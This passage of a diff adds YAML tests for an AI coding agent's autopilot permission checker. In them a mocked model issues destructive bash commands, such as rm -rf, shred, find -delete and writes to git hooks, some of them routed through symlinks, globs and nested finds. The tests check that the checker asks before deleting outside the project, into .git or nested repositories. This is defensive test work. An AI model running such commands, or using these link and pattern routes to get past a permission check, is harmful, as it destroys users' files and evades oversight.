+            "$.entries[1].body.messages[2].content[5].content": ["autopilot asks: it deletes the project's .git folder: glink/config"]
+            "$.entries[1].body.messages[2].content[6].content": ["autopilot asks: it deletes outside the project: app/out/f"]
+            "$.entries[1].body.messages[2].content[7].content": ["autopilot asks: it deletes outside the project: app/out/f"]
+            "$.entries[1].body.messages[2].content[8].content": ["autopilot asks: it deletes outside the project: app/out/f"]
+            "$.entries[1].body.messages[2].content[9].content": ["autopilot asks: it deletes outside the project: app/out/f"]
+      - id: ran
+        do: anthropic.received
+        with: { after: "${mark}", where: { $.route: messages } }
+        expect:
+          absent:
+            - "$.entries[1].body.messages[2].content[10].is_error"
+            - "$.entries[1].body.messages[2].content[11].is_error"
+            - "$.entries[1].body.messages[2].content[12].is_error"
+            - "$.entries[1].body.messages[2].content[13].is_error"
+            - "$.entries[1].body.messages[2].content[14].is_error"
+            - "$.entries[1].body.messages[2].content[15].is_error"
+      - id: kept-0
+        do: files.read
+        with: { root: hostile, path: "al91-${run.id}/elsewhere/f" }
+        eventually: { within: 20s, every: 200ms }
+        expect:
+          equal: { $.exists: true }
+      - id: kept-1
+        do: files.read
+        with: { root: hostile, path: "al91-${run.id}/elsewhere/sub/f" }
+        eventually: { within: 20s, every: 200ms }
+        expect:
+          equal: { $.exists: true }
+      - id: kept-2
+        do: files.read
+        with: { root: hostile, path: "al91-${run.id}/proj/data/d" }
+        eventually: { within: 20s, every: 200ms }
+        expect:
+          equal: { $.exists: true }
+      - id: kept-3
+        do: files.read
+        with: { root: hostile, path: "al91-${run.id}/proj/.env" }
+        eventually: { within: 20s, every: 200ms }
+        expect:
+          equal: { $.exists: true }
+
+  - id: al-92-patterns-that-go-through-links
+    name: "under --autopilot each path a pattern matches is judged where it leads, as a name written out is: a delete, a move or a write asks when a match goes through a link outside the project, into .git or to a settings file in the home folder, while a pattern whose matches stay in the project runs"
+    steps:
+      - id: repo-0
+        do: zest.run
+        with: { command: fixture, args: ["write", "hostile/al92-${run.id}/proj/.git/HEAD", "ref: refs/heads/main\n"] }
+        expect: { equal: { $.exit_code: 0 } }
+      - id: repo-1
+        do: zest.run
+        with: { command: fixture, args: ["write", "hostile/al92-${run.id}/proj/.git/objects/keep", ""] }
+        expect: { equal: { $.exit_code: 0 } }
+      - id: repo-2
+        do: zest.run
+        with: { command: fixture, args: ["write", "hostile/al92-${run.id}/proj/.git/refs/keep", ""] }
+        expect: { equal: { $.exit_code: 0 } }
+      - id: file-0
+        do: zest.run
+        with: { command: fixture, args: ["write", "hostile/al92-${run.id}/proj/app/a.txt", "kept\n"] }
+        expect: { equal: { $.exit_code: 0 } }
+      - id: file-1
+        do: zest.run
+        with: { command: fixture, args: ["write", "hostile/al92-${run.id}/proj/app/b.txt", "kept\n"] }
+        expect: { equal: { $.exit_code: 0 } }
+      - id: file-2
+        do: zest.run
+        with: { command: fixture, args: ["write", "hostile/al92-${run.id}/proj/lib/a.txt", "kept\n"] }
+        expect: { equal: { $.exit_code: 0 } }
+      - id: file-3
+        do: zest.run
+        with: { command: fixture, args: ["write", "hostile/al92-${run.id}/proj/x", "kept\n"] }
+        expect: { equal: { $.exit_code: 0 } }
+      - id: file-4
+        do: zest.run
+        with: { command: fixture, args: ["write", "hostile/al92-${run.id}/elsewhere/f", "kept\n"] }
+        expect: { equal: { $.exit_code: 0 } }
+      - id: file-5
+        do: zest.run
+        with: { command: fixture, args: ["write", "hostile/al92-${run.id}/home/.zest-none/a", "kept\n"] }
+        expect: { equal: { $.exit_code: 0 } }
+      - id: file-6
+        do: zest.run
+        with: { command: fixture, args: ["write", "hostile/al92-${run.id}/proj/.git/hooks/pre-commit", "kept\n"] }
+        expect: { equal: { $.exit_code: 0 } }
+      - id: link-0
+        do: zest.run
+        with: { command: fixture, args: ["link", "hostile/al92-${run.id}/proj/app/out", "../../elsewhere"] }
+        expect: { equal: { $.exit_code: 0 } }
+      - id: link-1
+        do: zest.run
+        with: { command: fixture, args: ["link", "hostile/al92-${run.id}/proj/old", "../elsewhere"] }
+        expect: { equal: { $.exit_code: 0 } }
+      - id: link-2
+        do: zest.run
+        with: { command: fixture, args: ["link", "hostile/al92-${run.id}/proj/glink", ".git"] }
+        expect: { equal: { $.exit_code: 0 } }
+      - id: link-3
+        do: zest.run
+        with: { command: fixture, args: ["link", "hostile/al92-${run.id}/proj/lib/rc", "../../home/.zest-none/a"] }
+        expect: { equal: { $.exit_code: 0 } }
+      - id: link-4
+        do: zest.run
+        with: { command: fixture, args: ["link", "hostile/al92-${run.id}/proj/app/in", "../lib"] }
+        expect: { equal: { $.exit_code: 0 } }
+      - id: answer
+        do: anthropic.respond
+        as: answers
+        with:
+          route: messages
+          answers:
+            - { anthropic: { content: [{ tool_use: { name: bash, input: { command: "touch asked-1; rm -f app/*/f" } } }, { tool_use: { name: bash, input: { command: "touch asked-2; rm -rf app/ou*/" } } }, { tool_use: { name: bash, input: { command: "touch asked-3; rm -f ol*/f" } } }, { tool_use: { name: bash, input: { command: "touch asked-4; rm -f gl*/HEAD" } } }, { tool_use: { name: bash, input: { command: "touch asked-5; mv app/*/f moved" } } }, { tool_use: { name: bash, input: { command: "touch asked-6; shred -u app/*/f" } } }, { tool_use: { name: bash, input: { command: "touch asked-7; find ap*/out/ -name f -delete" } } }, { tool_use: { name: bash, input: { command: "touch asked-8; cp x gl*/hooks/pre-commit" } } }, { tool_use: { name: bash, input: { command: "touch asked-9; echo x > gl*/hooks/pre-commit" } } }, { tool_use: { name: bash, input: { command: "touch asked-10; tee lib/r* < x" } } }, { tool_use: { name: bash, input: { command: "test -z \"$(ls | grep ^asked-)\"" } } }, { tool_use: { name: bash, input: { command: "rm -f app/i*/a.txt" } } }, { tool_use: { name: bash, input: { command: "rm -f app/b*" } } }, { tool_use: { name: bash, input: { command: "tee app/a* < x" } } }, { tool_use: { name: bash, input: { command: "rm -f app/ou*" } } }, { tool_use: { name: bash, input: { command: "test ! -e lib/a.txt && test ! -e app/b.txt && test ! -L app/out && test -e ../elsewhere/f" } } }] } }
+            - { anthropic: { text: "verdicts for ${run.id}." } }
+        expect: { equal: { $.active: true } }
+        save: { mark: $.last_seq }
+      - id: run
+        do: zest.run
+        with: { command: clean-print, args: ["al92-${run.id}", "--autopilot", "Judge for ${run.id}"] }
+        expect:
+          equal: { $.exit_code: 3, $.stdout_text: "verdicts for ${run.id}.\n" }
+      - id: answers-told
+        do: anthropic.received
+        with: { after: "${mark}", where: { $.route: messages } }
+        eventually: { within: 20s, every: 200ms }
+        expect:
+          equal: { $.count: 2, $.unmatched: 0 }
+          contains:
+            "$.entries[1].body.messages[2].content[0].content": ["autopilot asks: it deletes outside the project: app/out/f"]
+            "$.entries[1].body.messages[2].content[1].content": ["autopilot asks: it deletes outside the project: app/out/"]
+            "$.entries[1].body.messages[2].content[2].content": ["autopilot asks: it deletes outside the project: old/f"]
+            "$.entries[1].body.messages[2].content[3].content": ["autopilot asks: it deletes the project's .git folder: glink/HEAD"]
+            "$.entries[1].body.messages[2].content[4].content": ["autopilot asks: it deletes outside the project: app/out/f"]
+            "$.entries[1].body.messages[2].content[5].content": ["autopilot asks: it deletes outside the project: app/out/f"]
+            "$.entries[1].body.messages[2].content[6].content": ["autopilot asks: it deletes outside the project: app/out/"]
+            "$.entries[1].body.messages[2].content[7].content": ["autopilot asks: it writes a git hook or a repository's git config: gl*/hooks/pre-commit"]
+            "$.entries[1].body.messages[2].content[8].content": ["autopilot asks: it writes a git hook or a repository's git config: gl*/hooks/pre-commit"]
+            "$.entries[1].body.messages[2].content[9].content": ["autopilot asks: it writes to a settings file in your home folder: lib/r*"]
+      - id: ran
+        do: anthropic.received
+        with: { after: "${mark}", where: { $.route: messages } }
+        expect:
+          absent:
+            - "$.entries[1].body.messages[2].content[10].is_error"
+            - "$.entries[1].body.messages[2].content[11].is_error"
+            - "$.entries[1].body.messages[2].content[12].is_error"
+            - "$.entries[1].body.messages[2].content[13].is_error"
+            - "$.entries[1].body.messages[2].content[14].is_error"
+            - "$.entries[1].body.messages[2].content[15].is_error"
+      - id: kept-0
+        do: files.read
+        with: { root: hostile, path: "al92-${run.id}/elsewhere/f" }
+        eventually: { within: 20s, every: 200ms }
+        expect:
+          equal: { $.exists: true }
+      - id: kept-1
+        do: files.read
+        with: { root: hostile, path: "al92-${run.id}/home/.zest-none/a" }
+        eventually: { within: 20s, every: 200ms }
+        expect:
+          equal: { $.exists: true }
+
+  - id: al-93-more-ways-through-a-link
+    name: "under --autopilot rsync --delete, a find inside a find that follows its start and a find that starts at a link with /. ask when they delete behind a link that leads outside the project, and a path with .. below a match gets its own reason, while a trailing slash or a ./ around what a find finds never makes it the project's .git"
+    steps:
+      - id: repo-0
+        do: zest.run
+        with: { command: fixture, args: ["write", "hostile/al93-${run.id}/proj/.git/HEAD", "ref: refs/heads/main\n"] }
+        expect: { equal: { $.exit_code: 0 } }
+      - id: repo-1
+        do: zest.run
+        with: { command: fixture, args: ["write", "hostile/al93-${run.id}/proj/.git/objects/keep", ""] }
+        expect: { equal: { $.exit_code: 0 } }
+      - id: repo-2
+        do: zest.run
+        with: { command: fixture, args: ["write", "hostile/al93-${run.id}/proj/.git/refs/keep", ""] }
+        expect: { equal: { $.exit_code: 0 } }
+      - id: file-0
+        do: zest.run
+        with: { command: fixture, args: ["write", "hostile/al93-${run.id}/proj/app/a.txt", "kept\n"] }
+        expect: { equal: { $.exit_code: 0 } }
+      - id: file-1
+        do: zest.run
+        with: { command: fixture, args: ["write", "hostile/al93-${run.id}/proj/lib/__pycache__/m.pyc", "kept\n"] }
+        expect: { equal: { $.exit_code: 0 } }
+      - id: file-2
+        do: zest.run
+        with: { command: fixture, args: ["write", "hostile/al93-${run.id}/proj/lib/node_modules/n.js", "kept\n"] }
+        expect: { equal: { $.exit_code: 0 } }
+      - id: file-3
+        do: zest.run
+        with: { command: fixture, args: ["write", "hostile/al93-${run.id}/proj/lib/gone/f", "kept\n"] }
+        expect: { equal: { $.exit_code: 0 } }
+      - id: file-4
+        do: zest.run
+        with: { command: fixture, args: ["write", "hostile/al93-${run.id}/proj/src/s", "kept\n"] }
+        expect: { equal: { $.exit_code: 0 } }
+      - id: file-5
+        do: zest.run
+        with: { command: fixture, args: ["write", "hostile/al93-${run.id}/elsewhere/f", "kept\n"] }
+        expect: { equal: { $.exit_code: 0 } }
+      - id: link-0
+        do: zest.run
+        with: { command: fixture, args: ["link", "hostile/al93-${run.id}/proj/app/out", "../../elsewhere"] }
+        expect: { equal: { $.exit_code: 0 } }
+      - id: answer
+        do: anthropic.respond
+        as: answers
+        with:
+          route: messages
+          answers:
+            - { anthropic: { content: [{ tool_use: { name: bash, input: { command: "touch asked-1; rsync -a --delete src/ app/out" } } }, { tool_use: { name: bash, input: { command: "touch asked-2; find . -name app -exec find -H {}/out -name f -delete \\;" } } }, { tool_use: { name: bash, input: { command: "touch asked-3; find app/out/. -name f -delete" } } }, { tool_use: { name: bash, input: { command: "touch asked-4; find app -name a.txt -exec rm -rf {}/../b \\;" } } }, { tool_use: { name: bash, input: { command: "touch asked-5; find . -name none -exec rm -f /zest-none/{} \\;" } } }, { tool_use: { name: bash, input: { command: "test -z \"$(ls | grep ^asked-)\"" } } }, { tool_use: { name: bash, input: { command: "find lib -name __pycache__ -prune -exec rm -rf {}/ \\;" } } }, { tool_use: { name: bash, input: { command: "find . -name node_modules -prune -exec rm -rf {}/ \\;" } } }, { tool_use: { name: bash, input: { command: "find . -name gone -prune -exec rm -rf ./{} \\;" } } }, { tool_use: { name: bash, input: { command: "find . -name src -exec find {} -name s -delete \\;" } } }, { tool_use: { name: bash, input: { command: "test -z \"$(ls lib src)\"" } } }] } }
+            - { anthropic: { text: "verdicts for ${run.id}." } }
+        expect: { equal: { $.active: true } }
+        save: { mark: $.last_seq }
+      - id: run
+        do: zest.run
+        with: { command: clean-print, args: ["al93-${run.id}", "--autopilot", "Judge for ${run.id}"] }
+        expect:
+          equal: { $.exit_code: 3, $.stdout_text: "verdicts for ${run.id}.\n" }
+      - id: answers-told
+        do: anthropic.received
+        with: { after: "${mark}", where: { $.route: messages } }
+        eventually: { within: 20s, every: 200ms }
+        expect:
+          equal: { $.count: 2, $.unmatched: 0 }
+          contains:
+            "$.entries[1].body.messages[2].content[0].content": ["autopilot asks: it deletes outside the project: app/out/"]
+            "$.entries[1].body.messages[2].content[1].content": ["autopilot asks: it deletes outside the project: app/out/"]
+            "$.entries[1].body.messages[2].content[2].content": ["autopilot asks: it deletes outside the project: app/out/."]
+            "$.entries[1].body.messages[2].content[3].content": ["autopilot asks: it deletes a path with ..: app/../b"]
+            "$.entries[1].body.messages[2].content[4].content": ["autopilot asks: it deletes outside the project: /zest-none/{}"]
+      - id: ran
+        do: anthropic.received
+        with: { after: "${mark}", where: { $.route: messages } }
+        expect:
+          absent:
+            - "$.entries[1].body.messages[2].content[5].is_error"
+            - "$.entries[1].body.messages[2].content[6].is_error"
+            - "$.entries[1].body.messages[2].content[7].is_error"
+            - "$.entries[1].body.messages[2].content[8].is_error"
+            - "$.entries[1].body.messages[2].content[9].is_error"
+            - "$.entries[1].body.messages[2].content[10].is_error"
+      - id: kept-0
+        do: files.read
+        with: { root: hostile, path: "al93-${run.id}/elsewhere/f" }
+        eventually: { within: 20s, every: 200ms }
+        expect:
+          equal: { $.exists: true }
+
+  - id: al-94-more-cloud-verbs
+    name: "under --autopilot a gcloud or az command runs with a variable in any option after a verb that deletes nothing, such as register, execute-sql or tunnel, and after gcloud's --async, while one asks when a word Zest can't read follows az's update, which can be a group"
+    steps:
+      - id: file-0
+        do: zest.run
+        with: { command: fixture, args: ["write", "hostile/al94-${run.id}/proj/a", "kept\n"] }
+        expect: { equal: { $.exit_code: 0 } }
+      - id: answer
+        do: anthropic.respond
+        as: answers
+        with:
+          route: messages
+          answers:
+            - { anthropic: { content: [{ tool_use: { name: bash, input: { command: "touch asked-1; false && az iot du update \"$VERB\" -n x" } } }, { tool_use: { name: bash, input: { command: "touch asked-2; false && az maintenance update \"$V\"" } } }, { tool_use: { name: bash, input: { command: "touch asked-3; false && gcloud compute instances --async \"$VERB\" vm" } } }, { tool_use: { name: bash, input: { command: "test -z \"$(ls | grep ^asked-)\"" } } }, { tool_use: { name: bash, input: { command: "false && az provider register --namespace \"$N\" || true" } } }, { tool_use: { name: bash, input: { command: "false && az vm capture -n n --vhd-name-prefix \"$P\" || true" } } }, { tool_use: { name: bash, input: { command: "false && az vm generalize --ids \"$V\" || true" } } }, { tool_use: { name: bash, input: { command: "false && az sql db copy --dest-name \"$D\" || true" } } }, { tool_use: { name: bash, input: { command: "false && az policy state summarize --resource \"$R\" || true" } } }, { tool_use: { name: bash, input: { command: "false && az iot hub monitor-events --hub-name \"$H\" || true" } } }, { tool_use: { name: bash, input: { command: "false && az network bastion tunnel -n b --target-resource-id \"$R\" || true" } } }, { tool_use: { name: bash, input: { command: "false && az ssh vm --ip \"$I\" || true" } } }, { tool_use: { name: bash, input: { command: "false && az vm update --ids \"$V\" || true" } } }, { tool_use: { name: bash, input: { command: "false && gcloud spanner databases execute-sql d --sql \"$Q\" || true" } } }, { tool_use: { name: bash, input: { command: "false && gcloud storage sign-url gs://b/o --private-key-file \"$K\" || true" } } }, { tool_use: { name: bash, input: { command: "false && gcloud storage hash --hex \"$F\" || true" } } }, { tool_use: { name: bash, input: { command: "false && gcloud container fleet memberships register m --gke-uri \"$U\" || true" } } }, { tool_use: { name: bash, input: { command: "false && gcloud ml language analyze-sentiment --content \"$X\" || true" } } }, { tool_use: { name: bash, input: { command: "false && gcloud compute instances --async stop \"$VM\" || true" } } }] } }
+            - { anthropic: { text: "verdicts for ${run.id}." } }
+        expect: { equal: { $.active: true } }
+        save: { mark: $.last_seq }
+      - id: run
+        do: zest.run
+        with: { command: clean-print, args: ["al94-${run.id}", "--autopilot", "Judge for ${run.id}"] }
+        expect:
+          equal: { $.exit_code: 3, $.stdout_text: "verdicts for ${run.id}.\n" }
+      - id: answers-told
+        do: anthropic.received
+        with: { after: "${mark}", where: { $.route: messages } }
+        eventually: { within: 20s, every: 200ms }
+        expect:
+          equal: { $.count: 2, $.unmatched: 0 }
+          contains:
+            "$.entries[1].body.messages[2].content[0].content": ["autopilot asks: it runs a command Zest can't read: az iot du update \"$VERB\" -n x"]
+            "$.entries[1].body.messages[2].content[1].content": ["autopilot asks: it runs a command Zest can't read: az maintenance update \"$V\""]
+            "$.entries[1].body.messages[2].content[2].content": ["autopilot asks: it runs a command Zest can't read: gcloud compute instances --async \"$VERB\" vm"]
+      - id: ran
+        do: anthropic.received
+        with: { after: "${mark}", where: { $.route: messages } }
+        expect:
+          absent:
+            - "$.entries[1].body.messages[2].content[3].is_error"
+            - "$.entries[1].body.messages[2].content[4].is_error"
+            - "$.entries[1].body.messages[2].content[5].is_error"
+            - "$.entries[1].body.messages[2].content[6].is_error"
+            - "$.entries[1].body.messages[2].content[7].is_error"
+            - "$.entries[1].body.messages[2].content[8].is_error"
+            - "$.entries[1].body.messages[2].content[9].is_error"
+            - "$.entries[1].body.messages[2].content[10].is_error"
+            - "$.entries[1].body.messages[2].content[11].is_error"
+            - "$.entries[1].body.messages[2].content[12].is_error"
+            - "$.entries[1].body.messages[2].content[13].is_error"
+            - "$.entries[1].body.messages[2].content[14].is_error"
+            - "$.entries[1].body.messages[2].content[15].is_error"
+            - "$.entries[1].body.messages[2].content[16].is_error"
+            - "$.entries[1].body.messages[2].content[17].is_error"
+            - "$.entries[1].body.messages[2].content[18].is_error"
+      - id: kept-0
+        do: files.read
+        with: { root: hostile, path: "al94-${run.id}/proj/a" }
+        eventually: { within: 20s, every: 200ms }
+        expect:
+          equal: { $.exists: true }
+
+  - id: al-95-a-folder-that-is-its-own-repository
+    name: "under --autopilot a delete of a folder that is its own git repository asks and names it, also one deep inside the deleted folder or whose .git is a file, with rm, find and rsync, while its other files, a repository in a folder that can be rebuilt or in /tmp, and a move run"
+    steps:
+      - id: repo-0
+        do: zest.run
+        with: { command: fixture, args: ["write", "hostile/al95-${run.id}/proj/.git/HEAD", "ref: refs/heads/main\n"] }
+        expect: { equal: { $.exit_code: 0 } }
+      - id: repo-1
+        do: zest.run
+        with: { command: fixture, args: ["write", "hostile/al95-${run.id}/proj/.git/objects/keep", ""] }
+        expect: { equal: { $.exit_code: 0 } }
+      - id: repo-2
+        do: zest.run
+        with: { command: fixture, args: ["write", "hostile/al95-${run.id}/proj/.git/refs/keep", ""] }
+        expect: { equal: { $.exit_code: 0 } }
+      - id: file-0
+        do: zest.run
+        with: { command: fixture, args: ["write", "hostile/al95-${run.id}/proj/vendor/foo/.git/HEAD", "kept\n"] }
+        expect: { equal: { $.exit_code: 0 } }
+      - id: file-1
+        do: zest.run
+        with: { command: fixture, args: ["write", "hostile/al95-${run.id}/proj/vendor/foo/a.txt", "kept\n"] }
+        expect: { equal: { $.exit_code: 0 } }
+      - id: file-2
+        do: zest.run
+        with: { command: fixture, args: ["write", "hostile/al95-${run.id}/proj/vendor/foo/b.o", "kept\n"] }
+        expect: { equal: { $.exit_code: 0 } }
+      - id: file-3
+        do: zest.run
+        with: { command: fixture, args: ["write", "hostile/al95-${run.id}/proj/vendor/bar/a.txt", "kept\n"] }
+        expect: { equal: { $.exit_code: 0 } }
+      - id: file-4
+        do: zest.run
+        with: { command: fixture, args: ["write", "hostile/al95-${run.id}/proj/deep/a/b/.git/HEAD", "kept\n"] }
+        expect: { equal: { $.exit_code: 0 } }
+      - id: file-5
+        do: zest.run
+        with: { command: fixture, args: ["write", "hostile/al95-${run.id}/proj/sub/.git", "kept\n"] }
+        expect: { equal: { $.exit_code: 0 } }
+      - id: file-6
+        do: zest.run
+        with: { command: fixture, args: ["write", "hostile/al95-${run.id}/proj/sub/a", "kept\n"] }
+        expect: { equal: { $.exit_code: 0 } }
+      - id: file-7
+        do: zest.run
+        with: { command: fixture, args: ["write", "hostile/al95-${run.id}/proj/node_modules/pk/.git/HEAD", "kept\n"] }
+        expect: { equal: { $.exit_code: 0 } }
+      - id: file-8
+        do: zest.run
+        with: { command: fixture, args: ["write", "hostile/al95-${run.id}/proj/node_modules/pk/a", "kept\n"] }
+        expect: { equal: { $.exit_code: 0 } }
+      - id: file-9
+        do: zest.run
+        with: { command: fixture, args: ["write", "hostile/al95-${run.id}/proj/lib/tool/.git/HEAD", "kept\n"] }
+        expect: { equal: { $.exit_code: 0 } }
+      - id: file-10
+        do: zest.run
+        with: { command: fixture, args: ["write", "hostile/al95-${run.id}/proj/src/s", "kept\n"] }
+        expect: { equal: { $.exit_code: 0 } }
+      - id: answer
+        do: anthropic.respond
+        as: answers
+        with:
+          route: messages
+          answers:
+            - { anthropic: { content: [{ tool_use: { name: bash, input: { command: "touch asked-1; rm -rf vendor/foo" } } }, { tool_use: { name: bash, input: { command: "touch asked-2; rm -rf vendor" } } }, { tool_use: { name: bash, input: { command: "touch asked-3; rm -rf vendor/*" } } }, { tool_use: { name: bash, input: { command: "touch asked-4; rm -rf vendor/foo/.git" } } }, { tool_use: { name: bash, input: { command: "touch asked-5; rm -rf deep" } } }, { tool_use: { name: bash, input: { command: "touch asked-6; rm -rf sub" } } }, { tool_use: { name: bash, input: { command: "touch asked-7; rm -f sub/.git" } } }, { tool_use: { name: bash, input: { command: "touch asked-8; find vendor -delete" } } }, { tool_use: { name: bash, input: { command: "touch asked-9; find sub -type f -delete" } } }, { tool_use: { name: bash, input: { command: "touch asked-10; find . -name foo -exec rm -rf {} \\;" } } }, { tool_use: { name: bash, input: { command: "touch asked-11; find . -name vendor -exec sh -c 'rm -rf \"{}\"/foo' \\;" } } }, { tool_use: { name: bash, input: { command: "touch asked-12; rsync -a --delete src/ vendor/foo/" } } }, { tool_use: { name: bash, input: { command: "touch asked-13; rsync -a --remove-source-files vendor/foo/ copy/" } } }, { tool_use: { name: bash, input: { command: "test -z \"$(ls | grep ^asked-)\"" } } }, { tool_use: { name: bash, input: { command: "find vendor -name '*.o' -delete" } } }, { tool_use: { name: bash, input: { command: "rm vendor/foo/a.txt" } } }, { tool_use: { name: bash, input: { command: "rm -rf vendor/bar" } } }, { tool_use: { name: bash, input: { command: "rm -rf node_modules" } } }, { tool_use: { name: bash, input: { command: "mv lib/tool tool" } } }, { tool_use: { name: bash, input: { command: "rm -rf \"/tmp/zest-al95-${run.id}\"" } } }, { tool_use: { name: bash, input: { command: "test ! -e vendor/foo/b.o && test ! -e vendor/bar && test ! -e node_modules && test -e tool/.git/HEAD" } } }] } }
+            - { anthropic: { text: "verdicts for ${run.id}." } }
+        expect: { equal: { $.active: true } }
+        save: { mark: $.last_seq }
+      - id: run
+        do: zest.run
+        with: { command: clean-print, args: ["al95-${run.id}", "--autopilot", "Judge for ${run.id}"] }
+        expect:
+          equal: { $.exit_code: 3, $.stdout_text: "verdicts for ${run.id}.\n" }
+      - id: answers-told
+        do: anthropic.received
+        with: { after: "${mark}", where: { $.route: messages } }
+        eventually: { within: 20s, every: 200ms }
+        expect:
+          equal: { $.count: 2, $.unmatched: 0 }
+          contains:
+            "$.entries[1].body.messages[2].content[0].content": ["autopilot asks: it deletes a folder that is its own git repository, which /undo can't bring back: vendor/foo"]
+            "$.entries[1].body.messages[2].content[1].content": ["autopilot asks: it deletes a folder that is its own git repository, which /undo can't bring back: vendor/foo"]
+            "$.entries[1].body.messages[2].content[2].content": ["autopilot asks: it deletes a folder that is its own git repository, which /undo can't bring back: vendor/foo"]
+            "$.entries[1].body.messages[2].content[3].content": ["autopilot asks: it deletes a folder that is its own git repository, which /undo can't bring back: vendor/foo/.git"]
+            "$.entries[1].body.messages[2].content[4].content": ["autopilot asks: it deletes a folder that is its own git repository, which /undo can't bring back: deep/a/b"]
+            "$.entries[1].body.messages[2].content[5].content": ["autopilot asks: it deletes a folder that is its own git repository, which /undo can't bring back: sub"]
+            "$.entries[1].body.messages[2].content[6].content": ["autopilot asks: it deletes a folder that is its own git repository, which /undo can't bring back: sub/.git"]
+            "$.entries[1].body.messages[2].content[7].content": ["autopilot asks: it deletes a folder that is its own git repository, which /undo can't bring back: vendor/foo"]
+            "$.entries[1].body.messages[2].content[8].content": ["autopilot asks: it deletes a folder that is its own git repository, which /undo can't bring back: sub"]
+            "$.entries[1].body.messages[2].content[9].content": ["autopilot asks: it deletes a folder that is its own git repository, which /undo can't bring back: vendor/foo"]
+            "$.entries[1].body.messages[2].content[10].content": ["autopilot asks: it deletes a folder that is its own git repository, which /undo can't bring back: vendor/foo"]
+            "$.entries[1].body.messages[2].content[11].content": ["autopilot asks: it deletes a folder that is its own git repository, which /undo can't bring back: vendor/foo"]
+            "$.entries[1].body.messages[2].content[12].content": ["autopilot asks: it deletes a folder that is its own git repository, which /undo can't bring back: vendor/foo"]
+      - id: ran
+        do: anthropic.received
+        with: { after: "${mark}", where: { $.route: messages } }
+        expect:
+          absent:
+            - "$.entries[1].body.messages[2].content[13].is_error"
+            - "$.entries[1].body.messages[2].content[14].is_error"
+            - "$.entries[1].body.messages[2].content[15].is_error"
+            - "$.entries[1].body.messages[2].content[16].is_error"
+            - "$.entries[1].body.messages[2].content[17].is_error"
+            - "$.entries[1].body.messages[2].content[18].is_error"
+            - "$.entries[1].body.messages[2].content[19].is_error"
+            - "$.entries[1].body.messages[2].content[20].is_error"
+      - id: kept-0
+        do: files.read
+        with: { root: hostile, path: "al95-${run.id}/proj/vendor/foo/.git/HEAD" }
+        eventually: { within: 20s, every: 200ms }
+        expect:
+          equal: { $.exists: true }
+      - id: kept-1
+        do: files.read
+        with: { root: hostile, path: "al95-${run.id}/proj/deep/a/b/.git/HEAD" }
+        eventually: { within: 20s, every: 200ms }
+        expect:
+          equal: { $.exists: true }
+      - id: kept-2
+        do: files.read
+        with: { root: hostile, path: "al95-${run.id}/proj/sub/.git" }
+        eventually: { within: 20s, every: 200ms }
+        expect:
+          equal: { $.exists: true }
+
+  - id: al-96-egg-info-folders
+    name: "under --autopilot a folder whose name ends in .egg-info counts as one that can be rebuilt, so deleting it runs although git ignores it, by name, by pattern and with find, while a file of that name asks"
+    steps:
+      - id: repo-0
+        do: zest.run
+        with: { command: fixture, args: ["write", "hostile/al96-${run.id}/proj/.git/HEAD", "ref: refs/heads/main\n"] }
+        expect: { equal: { $.exit_code: 0 } }
+      - id: repo-1
+        do: zest.run
+        with: { command: fixture, args: ["write", "hostile/al96-${run.id}/proj/.git/objects/keep", ""] }
+        expect: { equal: { $.exit_code: 0 } }
+      - id: repo-2
+        do: zest.run
+        with: { command: fixture, args: ["write", "hostile/al96-${run.id}/proj/.git/refs/keep", ""] }
+        expect: { equal: { $.exit_code: 0 } }
+      - id: repo-3
+        do: zest.run
+        with: { command: fixture, args: ["write", "hostile/al96-${run.id}/proj/.gitignore", "*.egg-info\n"] }
+        expect: { equal: { $.exit_code: 0 } }
+      - id: file-0
+        do: zest.run
+        with: { command: fixture, args: ["write", "hostile/al96-${run.id}/proj/a.egg-info/PKG-INFO", "kept\n"] }
+        expect: { equal: { $.exit_code: 0 } }
+      - id: file-1
+        do: zest.run
+        with: { command: fixture, args: ["write", "hostile/al96-${run.id}/proj/src/b.egg-info/PKG-INFO", "kept\n"] }
+        expect: { equal: { $.exit_code: 0 } }
+      - id: file-2
+        do: zest.run
+        with: { command: fixture, args: ["write", "hostile/al96-${run.id}/proj/lib/c.egg-info/PKG-INFO", "kept\n"] }
+        expect: { equal: { $.exit_code: 0 } }
+      - id: file-3
+        do: zest.run
+        with: { command: fixture, args: ["write", "hostile/al96-${run.id}/proj/lib/m.py", "kept\n"] }
+        expect: { equal: { $.exit_code: 0 } }
+      - id: file-4
+        do: zest.run
+        with: { command: fixture, args: ["write", "hostile/al96-${run.id}/proj/d.egg-info", "kept\n"] }
+        expect: { equal: { $.exit_code: 0 } }
+      - id: answer
+        do: anthropic.respond
+        as: answers
+        with:
+          route: messages
+          answers:
+            - { anthropic: { content: [{ tool_use: { name: bash, input: { command: "touch asked-1; rm d.egg-info" } } }, { tool_use: { name: bash, input: { command: "touch asked-2; rm -rf *.egg-info" } } }, { tool_use: { name: bash, input: { command: "test -z \"$(ls | grep ^asked-)\"" } } }, { tool_use: { name: bash, input: { command: "rm -rf a.egg-info" } } }, { tool_use: { name: bash, input: { command: "rm -rf src/*.egg-info" } } }, { tool_use: { name: bash, input: { command: "find lib -name \"*.egg-info\" -prune -exec rm -rf {} +" } } }, { tool_use: { name: bash, input: { command: "test ! -e a.egg-info && test ! -e src/b.egg-info && test ! -e lib/c.egg-info" } } }] } }
+            - { anthropic: { text: "verdicts for ${run.id}." } }
+        expect: { equal: { $.active: true } }
+        save: { mark: $.last_seq }
+      - id: run
+        do: zest.run
+        with: { command: clean-print, args: ["al96-${run.id}", "--autopilot", "Judge for ${run.id}"] }
+        expect:
+          equal: { $.exit_code: 3, $.stdout_text: "verdicts for ${run.id}.\n" }
+      - id: answers-told
+        do: anthropic.received
+        with: { after: "${mark}", where: { $.route: messages } }
+        eventually: { within: 20s, every: 200ms }
+        expect:
+          equal: { $.count: 2, $.unmatched: 0 }
+          contains:
+            "$.entries[1].body.messages[2].content[0].content": ["autopilot asks: it deletes what git ignores, which /undo can't bring back: d.egg-info"]
+            "$.entries[1].body.messages[2].content[1].content": ["autopilot asks: it deletes what git ignores, which /undo can't bring back: *.egg-info"]
+      - id: ran
+        do: anthropic.received
+        with: { after: "${mark}", where: { $.route: messages } }
+        expect:
+          absent:
+            - "$.entries[1].body.messages[2].content[2].is_error"
+            - "$.entries[1].body.messages[2].content[3].is_error"
+            - "$.entries[1].body.messages[2].content[4].is_error"
+            - "$.entries[1].body.messages[2].content[5].is_error"
+            - "$.entries[1].body.messages[2].content[6].is_error"
+      - id: kept-0
+        do: files.read
+        with: { root: hostile, path: "al96-${run.id}/proj/d.egg-info" }
